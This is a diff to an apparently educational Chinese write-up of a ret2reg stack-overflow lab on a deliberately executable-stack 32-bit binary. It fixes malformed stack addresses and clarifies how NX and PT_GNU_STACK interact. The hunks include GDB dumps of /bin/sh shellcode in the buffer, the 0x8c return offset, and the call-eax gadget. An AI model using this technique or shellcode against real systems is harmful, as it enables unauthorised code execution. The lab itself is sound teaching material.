@@ -53,7 +53,7 @@ int main(void) {
 | PIE | No PIE (0x8048000) |
 | 栈 | Stack: Executable，RWX: Has RWX segments |
 
-`readelf -l` 的 `GNU_STACK` 是 `RWE`。checksec 的 NX 行显示内核支持 NX，但这个 ELF 主动请求了可执行栈；这是为复现 ret2reg 故意用 `-z execstack` 的结果。现代默认编译（NX 开启、栈不可执行）下，同样的 shellcode 会 `SIGSEGV`。
+`readelf -l` 的 `GNU_STACK` 是 `RWE`。这里要区分两件事：系统/CPU 支持 NX，不等于当前进程的每个内存页都不可执行；本 ELF 通过 `PT_GNU_STACK` 主动请求了可执行栈，加载后栈页带执行权限，`checksec` 的 `Stack: Executable` 和 `RWX: Has RWX segments` 反映的是这个请求。默认的 NX 编译下栈页不可执行，同样的 shellcode 会 `SIGSEGV`。
 
 ## 3. 关键地址与偏移
 
@@ -70,10 +70,10 @@ cyclic 实测：
 
 ```text
 Breakpoint at 0x80491c1 (vuln 的 ret)
-eax = 0xfffffcbb0       <- buf
+eax = 0xffffcbb0       <- buf
 ebp = 0x6261616a        -> 0x88
-esp = 0xfffffcc3c
-0xfffffcc3c: 0x6261616b  -> 0x8c
+esp = 0xffffcc3c
+0xffffcc3c: 0x6261616b  -> 0x8c
 ```
 
 `buf` 到返回地址的偏移是 `0x8c`（不是常见的 `0x80`，因为 `-O0` 给 `buf` 分配了 `0x88` 字节）。
@@ -99,20 +99,20 @@ p.send(payload)
 在 `vuln` 的 `ret` 处：
 
 ```text
-at ret: eax=0xfffffcbb0 ebp=0xdeadbeef esp=0xfffffcc3c
-0xfffffcbb0: 0x6a 0x68 0x68 0x2f 0x2f 0x2f 0x73 0x68
-0xfffffcbb8: 0x2f 0x62 0x69 0x6e 0x89 0xe3 0x68 0x01
+at ret: eax=0xffffcbb0 ebp=0xdeadbeef esp=0xffffcc3c
+0xffffcbb0: 0x6a 0x68 0x68 0x2f 0x2f 0x2f 0x73 0x68
+0xffffcbb8: 0x2f 0x62 0x69 0x6e 0x89 0xe3 0x68 0x01
 => 0x80491c1 <vuln+39>: ret
 ```
 
 `si` 执行 `ret` 后：
 
 ```text
-after ret: eip=0x804918f eax=0xfffffcbb0
+after ret: eip=0x804918f eax=0xffffcbb0
 => 0x804918f <dispatch+9>: call *%eax
-0xfffffcbb0: push $0x68
-0xfffffcbb2: push $0x732f2f2f
-0xfffffcbb7: push $0x6e69622f
+0xffffcbb0: push $0x68
+0xffffcbb2: push $0x732f2f2f
+0xffffcbb7: push $0x6e69622f
 ...
 ```
 
